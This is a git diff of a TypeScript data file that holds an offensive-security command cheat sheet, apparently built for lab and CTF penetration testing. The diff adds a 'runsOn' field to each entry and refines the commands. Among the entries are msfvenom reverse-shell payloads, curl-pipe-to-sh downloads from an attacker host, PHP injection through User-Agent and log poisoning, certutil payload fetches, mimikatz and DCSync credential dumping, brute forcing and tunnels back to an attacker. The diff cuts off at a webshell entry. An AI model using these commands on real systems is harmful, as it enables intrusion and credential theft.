@@ -19,10 +19,11 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     id: 'nmap-quick',
     title: 'Fast SYN Scan (Top 1000 Ports)',
     category: 'network',
-    description: 'Speedy initial discovery of open TCP ports with version detection and default safe scripts.',
-    commandTemplate: 'nmap -sC -sV -Pn --min-rate 2000 -oN nmap_quick.txt {TARGET_IP}',
+    description: 'SYN scan of the top 1000 TCP ports with version detection and default scripts. A SYN scan needs root, hence sudo.',
+    commandTemplate: 'sudo nmap -sS -sC -sV -Pn --min-rate 2000 -oN nmap_quick.txt {TARGET_IP}',
     tags: ['nmap', 'recon', 'scan', 'tcp'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'nmap-full',
@@ -31,7 +32,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Scan all 65,535 TCP ports at a high packet rate, saving output to all formats.',
     commandTemplate: 'nmap -p- -sC -sV -Pn --min-rate 3000 -oA nmap_full {TARGET_IP}',
     tags: ['nmap', 'all-ports', 'recon', 'full'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'nmap-udp',
@@ -40,16 +42,18 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Quick scan of the most common 20 UDP ports (SNMP, TFTP, DNS, NTP, DHCP).',
     commandTemplate: 'sudo nmap -sU --top-ports 20 -Pn --open -oN nmap_udp.txt {TARGET_IP}',
     tags: ['nmap', 'udp', 'snmp', 'recon'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'nmap-vuln',
     title: 'Nmap NSE Vulnerability Audit Scripts',
     category: 'network',
-    description: 'Run all Nmap Vuln & Exploit category scripts against active discovered ports.',
+    description: "Runs the Nmap scripts that are in both the vuln and safe categories, so it skips intrusive checks. Drop \"and safe\" only on a lab box you may stress.",
     commandTemplate: 'nmap --script "vuln and safe" -Pn -oN nmap_vuln.txt {TARGET_IP}',
     tags: ['nmap', 'nse', 'cve', 'vuln'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'rustscan-turbo',
@@ -58,7 +62,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Fast asynchronous port scanner piping discovered open ports directly into detailed Nmap.',
     commandTemplate: 'rustscan -a {TARGET_IP} -r 1-65535 --ulimit 5000 -- -sC -sV -oN rustscan.txt',
     tags: ['rustscan', 'fast', 'recon'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'masscan-rapid',
@@ -67,7 +72,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Blazing fast raw packet scanner across entire target subnet on default interface.',
     commandTemplate: 'sudo masscan -p1-65535 {TARGET_IP}/24 --rate=5000 -e {INTERFACE} -oL masscan.txt',
     tags: ['masscan', 'recon', 'cidr'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
 
   // =================== 02. WEB ENUMERATION & FUZZING ===================
@@ -78,16 +84,18 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'High-speed directory enumeration with auto-calibrated filtering and extension recursion.',
     commandTemplate: 'ffuf -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -u http://{TARGET_IP}/FUZZ -e .php,.html,.txt,.bak,.js -ac -mc 200,301,302,403',
     tags: ['ffuf', 'web', 'fuzz', 'dir'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'ffuf-vhost',
     title: 'ffuf VHost / Virtual Subdomain Fuzzing',
     category: 'web',
-    description: 'Fuzz HTTP Host header for virtual hosts; use -fs to filter default baseline size.',
-    commandTemplate: 'ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://{TARGET_IP} -H "Host: FUZZ.target.htb" -mc 200,301,302 -fs 1234',
+    description: "Fuzz the Host header for virtual hosts. -ac filters the default response automatically; if results are noisy, note the size of a wrong answer and add -fs with it.",
+    commandTemplate: "ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://{TARGET_IP} -H \"Host: FUZZ.{DOMAIN}\" -mc 200,301,302,403 -ac",
     tags: ['ffuf', 'vhost', 'subdomain', 'dns'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'ffuf-param',
@@ -96,7 +104,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Fuzz hidden query parameters on target page.',
     commandTemplate: 'ffuf -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -u "http://{TARGET_IP}/index.php?FUZZ=test" -ac',
     tags: ['ffuf', 'params', 'query'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'gobuster-dir',
@@ -105,7 +114,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Standard Go-based multithreaded directory search.',
     commandTemplate: 'gobuster dir -u http://{TARGET_IP}/ -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,txt,html,sh,json -t 40 -b 404',
     tags: ['gobuster', 'web', 'dir'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'feroxbuster-recurse',
@@ -114,7 +124,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Deep Rust recursive crawler with smart 404 detection and auto-extract.',
     commandTemplate: 'feroxbuster -u http://{TARGET_IP}/ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-words.txt -x php,asp,aspx,jsp -d 2',
     tags: ['feroxbuster', 'recursive', 'crawler'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'nikto-scan',
@@ -123,7 +134,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Exhaustive web server check for outdated components, index files, and CGI leaks.',
     commandTemplate: 'nikto -h http://{TARGET_IP} -Tuning 123bde -o nikto_{TARGET_IP}.html -Format htm',
     tags: ['nikto', 'web', 'misconfig'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'wpscan-full',
@@ -132,7 +144,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Enumerate vulnerable plugins, themes, and usernames on WordPress sites.',
     commandTemplate: 'wpscan --url http://{TARGET_IP}/ --enumerate ap,at,u,cb --plugins-detection aggressive',
     tags: ['wpscan', 'wordpress', 'cms'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
 
   // =================== 03. EXPLOITATION & PAYLOADS ===================
@@ -143,7 +156,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Batch automated SQL injection extraction with risk and level escalation.',
     commandTemplate: 'sqlmap -u "http://{TARGET_IP}/item.php?id=1" --batch --random-agent --level=3 --risk=2 --dbs',
     tags: ['sqlmap', 'sqli', 'database', 'dump'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'sqlmap-post',
@@ -152,7 +166,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Pass raw saved Burp Suite POST request file to extract DB tables.',
     commandTemplate: 'sqlmap -r request.txt -p username --batch --current-db --dump',
     tags: ['sqlmap', 'burp', 'post', 'sqli'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'lfi-filter-wrapper',
@@ -161,7 +176,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Read source code of PHP scripts through base64 conversion filter.',
     commandTemplate: 'http://{TARGET_IP}/index.php?page=php://filter/convert.base64-encode/resource=config.php',
     tags: ['lfi', 'php-filter', 'source-leak'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'attacker'
   },
   {
     id: 'lfi-proc-self-environ',
@@ -170,25 +186,28 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Inject User-Agent payload into environment file for code execution.',
     commandTemplate: 'curl -s -H "User-Agent: <?php system(\'id\'); ?>" "http://{TARGET_IP}/view.php?file=/proc/self/environ"',
     tags: ['lfi', 'rce', 'proc'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'attacker'
   },
   {
     id: 'msfvenom-elf-rev',
-    title: 'msfvenom Linux x64 Staged Reverse TCP ELF',
+    title: "msfvenom Linux x64 Stageless Reverse Shell ELF",
     category: 'exploitation',
-    description: 'Compile standalone ELF reverse shell binary for x64 Linux target.',
+    description: "Build a standalone ELF reverse shell for x64 Linux. Stageless, so a plain nc listener catches it.",
     commandTemplate: 'msfvenom -p linux/x64/shell_reverse_tcp LHOST={LHOST} LPORT={LPORT} -f elf -o shell.elf',
     tags: ['msfvenom', 'payload', 'elf', 'linux'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'attacker'
   },
   {
     id: 'msfvenom-windows-exe',
     title: 'msfvenom Windows x64 Reverse Meterpreter EXE',
     category: 'exploitation',
-    description: 'Generate raw Windows x64 executable reverse meterpreter.',
+    description: "Build a Windows x64 Meterpreter EXE. Meterpreter is staged: catch it with msfconsole exploit/multi/handler using the same payload, not nc.",
     commandTemplate: 'msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST={LHOST} LPORT={LPORT} -f exe -o payload.exe',
     tags: ['msfvenom', 'meterpreter', 'exe', 'windows'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'attacker'
   },
 
   // =================== 04. LINUX PRIVILEGE ESCALATION ===================
@@ -197,7 +216,7 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     title: 'TTY Interactive Shell Stabilization (Python + stty)',
     category: 'linux-privesc',
     description: 'Upgrade dumb reverse shell to fully interactive pseudo-terminal with tab completion and arrow keys.',
-    commandTemplate: 'python3 -c \'import pty; pty.spawn("/bin/bash")\'\n# Press Ctrl+Z to background shell\nstty raw -echo; fg\nexport TERM=xterm-256color\nstty rows 38 columns 140',
+    commandTemplate: "# In the reverse shell on the target:\npython3 -c 'import pty; pty.spawn(\"/bin/bash\")'\n\n# Press Ctrl+Z, then on your machine:\nstty raw -echo; fg\n\n# Back in the target shell:\nexport TERM=xterm-256color\nstty rows 38 columns 140",
     tags: ['tty', 'pty', 'shell-upgrade', 'stty'],
     platform: 'Linux'
   },
@@ -208,16 +227,18 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Download and execute LinPEAS directly in bash memory without writing to disk.',
     commandTemplate: 'curl -L http://{LHOST}:8000/linpeas.sh | sh',
     tags: ['linpeas', 'privesc', 'automated', 'curl'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'target'
   },
   {
     id: 'suid-find',
     title: 'SUID Binaries Exhaustive Discovery',
     category: 'linux-privesc',
-    description: 'List all binaries on the filesystem with the SUID bit set, ignoring proc and dev.',
+    description: "List every file with the SUID bit set. Permission errors are hidden.",
     commandTemplate: 'find / -perm -4000 -type f -exec ls -la {} 2>/dev/null \\;',
     tags: ['suid', 'privesc', 'find'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'target'
   },
   {
     id: 'linux-capabilities',
@@ -226,7 +247,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Check binaries granted dangerous capabilities like cap_setuid or cap_dac_read_search.',
     commandTemplate: 'getcap -r / 2>/dev/null',
     tags: ['capabilities', 'getcap', 'privesc'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'target'
   },
   {
     id: 'sudo-check',
@@ -235,7 +257,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Check current user sudo permissions without or with password.',
     commandTemplate: 'sudo -l',
     tags: ['sudo', 'privesc', 'gtfobins'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'target'
   },
   {
     id: 'internal-ports-ss',
@@ -244,16 +267,18 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Identify services running locally on 127.0.0.1 not exposed on external interfaces.',
     commandTemplate: 'ss -tulpn | grep LISTEN',
     tags: ['ports', 'network', 'internal', 'localhost'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'target'
   },
   {
     id: 'crontab-discovery',
     title: 'Crontabs & Scheduled System Jobs',
     category: 'linux-privesc',
-    description: 'Inspect system-wide crontab files, hourly/daily tasks, and pspy monitored jobs.',
+    description: "Read the system crontab, the cron.* folders and the per-user crontab folder. Use pspy to catch jobs you cannot read.",
     commandTemplate: 'cat /etc/crontab /etc/cron.*/* 2>/dev/null; ls -la /var/spool/cron/crontabs/',
     tags: ['cron', 'scheduled-tasks', 'privesc'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'target'
   },
 
   // =================== 05. WINDOWS & ACTIVE DIRECTORY ===================
@@ -264,7 +289,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Collect all Active Directory objects, trusts, ACLs, and sessions into zip archive.',
     commandTemplate: '.\\SharpHound.exe -c All,GPOLocalGroup --zipfilename htb_ad.zip',
     tags: ['bloodhound', 'sharphound', 'ad', 'collector'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
   {
     id: 'powerview-enum',
@@ -273,16 +299,18 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Import PowerView and list domain controllers, domain users, and admin groups.',
     commandTemplate: 'powershell -ep bypass\nImport-Module .\\PowerView.ps1\nGet-DomainUser -SPN | select samaccountname,serviceprincipalname\nGet-DomainGroupMember -Identity "Domain Admins"',
     tags: ['powerview', 'active-directory', 'kerberoasting'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
   {
     id: 'impacket-getuserspns',
     title: 'Impacket GetUserSPNs (Kerberoasting)',
     category: 'active-directory',
     description: 'Request Kerberos TGS tickets for accounts with SPNs and output format for Hashcat / John.',
-    commandTemplate: 'impacket-GetUserSPNs {DOMAIN}/{USER}:{PASSWORD} -dc-ip {TARGET_IP} -request -outputfile hashes.kerberoast',
+    commandTemplate: "impacket-GetUserSPNs {DOMAIN}/{USER}:{PASSWORD} -dc-ip {TARGET_IP} -request -outputfile hashes.kerberoast",
     tags: ['impacket', 'kerberoast', 'spn', 'tgs'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'attacker'
   },
   {
     id: 'impacket-secretsdump',
@@ -291,16 +319,18 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'DCSync entire domain credentials directly over RPC using domain admin account.',
     commandTemplate: 'impacket-secretsdump {DOMAIN}/{USER}:{PASSWORD}@{TARGET_IP} -just-dc-ntlm',
     tags: ['impacket', 'secretsdump', 'dcsync', 'ntds'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'attacker'
   },
   {
     id: 'evil-winrm-connect',
     title: 'Evil-WinRM Remote PowerShell Access',
     category: 'active-directory',
-    description: 'Connect to Windows target over WinRM port 5985 with credentials or Pass-The-Hash.',
-    commandTemplate: 'evil-winrm -i {TARGET_IP} -u {USER} -p "{PASSWORD}" -s /opt/scripts',
+    description: "Connect to Windows over WinRM (5985) with a password. For pass-the-hash use -H with the NT hash instead of -p.",
+    commandTemplate: "evil-winrm -i {TARGET_IP} -u {USER} -p \"{PASSWORD}\"",
     tags: ['evil-winrm', 'winrm', 'shell', 'pth'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'attacker'
   },
   {
     id: 'netexec-smb',
@@ -309,7 +339,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Check SMB credentials validity, local admin status (Pwn3d!), and password policies.',
     commandTemplate: 'nxc smb {TARGET_IP} -u {USER} -p "{PASSWORD}" --shares',
     tags: ['netexec', 'cme', 'smb', 'shares'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'attacker'
   },
   {
     id: 'mimikatz-sekurlsa',
@@ -318,7 +349,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Dump plaintext passwords and NTLM hashes from memory of LSASS process.',
     commandTemplate: 'privilege::debug\nsekurlsa::logonpasswords\nlsadump::sam\nlsadump::lsa /patch',
     tags: ['mimikatz', 'lsass', 'hashes', 'privesc'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
 
   // =================== 06. PIVOTING & TUNNELING ===================
@@ -326,19 +358,21 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     id: 'chisel-server',
     title: 'Chisel Attacker Reverse Tunnel Server',
     category: 'pivoting',
-    description: 'Start Chisel reverse tunnel listener on attacker machine on port 8000.',
-    commandTemplate: './chisel server -p 8000 --reverse',
+    description: "Start the Chisel server on your machine in reverse mode. Port 8001 keeps it clear of a Python web server on 8000.",
+    commandTemplate: "./chisel server -p 8001 --reverse",
     tags: ['chisel', 'pivot', 'socks5', 'tunnel'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'chisel-client',
     title: 'Chisel Victim Reverse Socks Pivot',
     category: 'pivoting',
-    description: 'Connect back to attacker server and open socks5 proxy port 1080 to access internal network.',
-    commandTemplate: './chisel client {LHOST}:8000 R:socks',
+    description: "Run on the pivot host: connects back to your server and opens a SOCKS5 proxy on your machine at 127.0.0.1:1080 (use it with proxychains).",
+    commandTemplate: "./chisel client {LHOST}:8001 R:socks",
     tags: ['chisel', 'pivot', 'socks', 'tunnel'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'target'
   },
   {
     id: 'ssh-dynamic-socks',
@@ -347,7 +381,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Open a local SOCKS5 proxy on port 1080 routed through target SSH host.',
     commandTemplate: 'ssh -D 1080 -f -C -q -N {USER}@{TARGET_IP}',
     tags: ['ssh', 'socks5', 'proxychains', 'pivot'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'ssh-local-forward',
@@ -356,14 +391,15 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Forward target internal port (e.g. 8443) to local port 9999 on attacker machine.',
     commandTemplate: 'ssh -L 9999:127.0.0.1:8443 {USER}@{TARGET_IP} -N',
     tags: ['ssh', 'local-forward', 'tunnel'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'ligolo-ng-setup',
     title: 'Ligolo-ng High-Performance TUN Interface Pivot',
     category: 'pivoting',
-    description: 'Fast userland tunnel creating real system tun adapter for seamless Nmap/Metasploit routing.',
-    commandTemplate: '# On Attacker:\nsudo ip tuntap add user $(whoami) mode tun ligolo\nsudo ip link set ligolo up\n./proxy -selfcert -laddr 0.0.0.0:11601\n\n# On Compromised Host:\n./agent -connect {LHOST}:11601 -ignore-cert\n\n# Add route on Attacker:\nsudo ip route add 172.16.1.0/24 dev ligolo',
+    description: "Route a whole internal subnet through the pivot host as if you were on it, so nmap and other tools work without proxychains. Commands are for ligolo-ng v0.6 or newer. Replace 172.16.1.0/24 with the subnet you see in `ip a` (or `ipconfig`) on the pivot host.",
+    commandTemplate: "# On your machine (the proxy creates the TUN interface itself):\nsudo ./proxy -selfcert -laddr 0.0.0.0:11601\n\n# On the pivot host (agent.exe on Windows):\n./agent -connect {LHOST}:11601 -ignore-cert\n\n# In the proxy console:\nsession\ninterface_create --name ligolo\ninterface_add_route --name ligolo --route 172.16.1.0/24\ntunnel_start --tun ligolo",
     tags: ['ligolo', 'tun', 'fast-pivot', 'vpn'],
     platform: 'Both'
   },
@@ -374,7 +410,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Redirect traffic hitting port 8080 on compromised host straight to attacker listener.',
     commandTemplate: 'socat TCP-LISTEN:8080,fork,reuseaddr TCP:{LHOST}:{LPORT}',
     tags: ['socat', 'relay', 'pivot', 'port-forward'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'target'
   },
 
   // =================== 07. FILE TRANSFERS ===================
@@ -385,34 +422,38 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Spawn quick HTTP file hosting server on attacker machine on port 8000.',
     commandTemplate: 'python3 -m http.server 8000',
     tags: ['python', 'http', 'download'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'powershell-webrequest',
     title: 'PowerShell In-Memory Download & Execute',
     category: 'file-transfer',
-    description: 'Download payload from attacker HTTP server into Windows target.',
+    description: "Download a file from your HTTP server to the Windows target. It is saved to disk, not run in memory.",
     commandTemplate: 'powershell -c "Invoke-WebRequest -Uri http://{LHOST}:8000/shell.exe -OutFile C:\\Windows\\Temp\\shell.exe"',
     tags: ['powershell', 'iwr', 'download', 'windows'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
   {
     id: 'certutil-download',
     title: 'Certutil.exe Windows Native File Fetcher',
     category: 'file-transfer',
     description: 'Use built-in Windows certutil utility to download files bypassing standard restrictions.',
-    commandTemplate: 'certutil -urlcache -split -f http://{LHOST}:8000/payload.exe C:\\Temp\\payload.exe',
+    commandTemplate: "certutil -urlcache -split -f http://{LHOST}:8000/payload.exe C:\\Windows\\Temp\\payload.exe",
     tags: ['certutil', 'lolbas', 'windows', 'download'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'target'
   },
   {
     id: 'impacket-smbserver',
     title: 'Impacket SMB Server File Share',
     category: 'file-transfer',
-    description: 'Host local folder as unauthenticated SMB share accessible by Windows machines.',
-    commandTemplate: 'sudo impacket-smbserver share $(pwd) -smb2support',
+    description: "Share the current folder over SMB with a username and password. Windows 10 and later refuse guest access to SMB shares, so connect with these credentials.",
+    commandTemplate: "sudo impacket-smbserver share $(pwd) -smb2support -username zb -password zb",
     tags: ['impacket', 'smb', 'transfer'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
 
   // =================== ADDITIONAL RECON & NETWORK DISCOVERY ===================
@@ -423,7 +464,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Query SNMP management information base using default public community string.',
     commandTemplate: 'snmpwalk -v 2c -c public {TARGET_IP}',
     tags: ['snmp', 'recon', 'udp'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'onesixtyone-brute',
@@ -432,16 +474,18 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Rapidly brute-force SNMP community strings from wordlist against target host.',
     commandTemplate: 'onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt {TARGET_IP}',
     tags: ['snmp', 'bruteforce', 'recon'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'rpcclient-null',
     title: 'rpcclient Anonymous / Null Session User Enum',
     category: 'network',
     description: 'Establish null session to RPC endpoint and list domain users, groups, and password policy.',
-    commandTemplate: 'rpcclient -U "" -N {TARGET_IP} -c "enumdomusers; querydispinfo; enumdomgroups"',
+    commandTemplate: "rpcclient -U \"\" -N {TARGET_IP} -c \"enumdomusers; querydispinfo; enumdomgroups; getdompwinfo\"",
     tags: ['rpc', 'null-session', 'smb', 'active-directory'],
-    platform: 'Windows'
+    platform: 'Windows',
+    runsOn: 'attacker'
   },
   {
     id: 'smbmap-guest',
@@ -450,7 +494,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Check SMB permissions across all shares anonymously without credentials.',
     commandTemplate: 'smbmap -H {TARGET_IP} -u "" -p ""',
     tags: ['smb', 'smbmap', 'shares', 'recon'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'dig-axfr',
@@ -459,7 +504,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Attempt full DNS zone transfer from target nameserver to expose all subdomains.',
     commandTemplate: 'dig axfr @{TARGET_IP} {DOMAIN}',
     tags: ['dns', 'axfr', 'zone-transfer', 'recon'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
 
   // =================== ADDITIONAL WEB ENUMERATION & EXPLOITATION ===================
@@ -470,7 +516,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'High-potency SQL injection test checking all HTTP headers, cookies, and injection boundaries.',
     commandTemplate: 'sqlmap -u "http://{TARGET_IP}/page?id=1" --batch --risk=3 --level=5 --threads=4 --dbs',
     tags: ['sqlmap', 'sqli', 'web', 'advanced'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'jwt-crack',
@@ -479,7 +526,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Crack HS256 signed JSON Web Token secrets offline using rockyou wordlist.',
     commandTemplate: 'hashcat -m 16500 jwt.txt /usr/share/wordlists/rockyou.txt',
     tags: ['jwt', 'hashcat', 'crypto', 'web'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'graphql-introspection',
@@ -488,7 +536,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Query GraphQL endpoint for full type schema, queries, mutations, and hidden fields.',
     commandTemplate: 'curl -s -X POST -H "Content-Type: application/json" -d \'{"query":"{__schema{types{name,fields{name}}}}"}\' http://{TARGET_IP}/graphql | jq .',
     tags: ['graphql', 'api', 'introspection', 'web'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'git-dump',
@@ -497,7 +546,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Dump full repository commits and source code from misconfigured public /.git/ directory.',
     commandTemplate: 'git-dumper http://{TARGET_IP}/.git/ ./git-dump',
     tags: ['git', 'source-leak', 'git-dumper', 'web'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'lfi-log-poison',
@@ -506,7 +556,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Inject PHP execution payload into web server access log, then include via LFI.',
     commandTemplate: 'curl -s -A "<?php system(\\$_GET[\'cmd\']); ?>" http://{TARGET_IP}/ && curl "http://{TARGET_IP}/index.php?page=/var/log/apache2/access.log&cmd=id"',
     tags: ['lfi', 'rce', 'log-poisoning', 'apache'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'attacker'
   },
 
   // =================== ADDITIONAL EXPLOITATION & CRACKING ===================
@@ -517,7 +568,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'High-speed GPU cracking of Windows NTLM hashes dumped from SAM or NTDS.dit.',
     commandTemplate: 'hashcat -m 1000 ntlm.hashes /usr/share/wordlists/rockyou.txt -O',
     tags: ['hashcat', 'ntlm', 'cracking', 'windows'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'hashcat-sha512',
@@ -526,7 +578,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Crack SHA512crypt ($6$) passwords dumped from Linux /etc/shadow.',
     commandTemplate: 'hashcat -m 1800 shadow.hashes /usr/share/wordlists/rockyou.txt -O',
     tags: ['hashcat', 'shadow', 'sha512', 'linux'],
-    platform: 'Linux'
+    platform: 'Linux',
+    runsOn: 'attacker'
   },
   {
     id: 'hashcat-kerberoast',
@@ -535,7 +588,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Crack Kerberoasted Service Principal Name tickets to reveal service account passwords.',
     commandTemplate: 'hashcat -m 13100 kerberoast.hashes /usr/share/wordlists/rockyou.txt -O',
     tags: ['hashcat', 'kerberoast', 'tgs', 'active-directory'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'hashcat-asrep',
@@ -544,7 +598,8 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Crack AS-REP hashes captured for accounts with Kerberos preauthentication disabled.',
     commandTemplate: 'hashcat -m 18200 asrep.hashes /usr/share/wordlists/rockyou.txt -O',
     tags: ['hashcat', 'asrep', 'kerberos', 'active-directory'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'hydra-ssh',
@@ -553,16 +608,18 @@ export const INITIAL_CHEATSHEET: CheatsheetCommand[] = [
     description: 'Brute-force SSH service credentials using rockyou password list.',
     commandTemplate: 'hydra -l {USER} -P /usr/share/wordlists/rockyou.txt {TARGET_IP} ssh -t 4',
     tags: ['hydra', 'ssh', 'bruteforce'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'hydra-http-post',
     title: 'Hydra Web Login Form Brute Force',
     category: 'exploitation',
     description: 'Target HTTP POST web login endpoint with username and password dictionary.',
-    commandTemplate: 'hydra -l admin -P /usr/share/wordlists/rockyou.txt {TARGET_IP} http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid credentials"',
+    commandTemplate: "hydra -l {USER} -P /usr/share/wordlists/rockyou.txt {TARGET_IP} http-post-form \"/login:username=^USER^&password=^PASS^:F=Invalid credentials\"",
     tags: ['hydra', 'http', 'web', 'bruteforce'],
-    platform: 'Both'
+    platform: 'Both',
+    runsOn: 'attacker'
   },
   {
     id: 'php-mini-webshell',
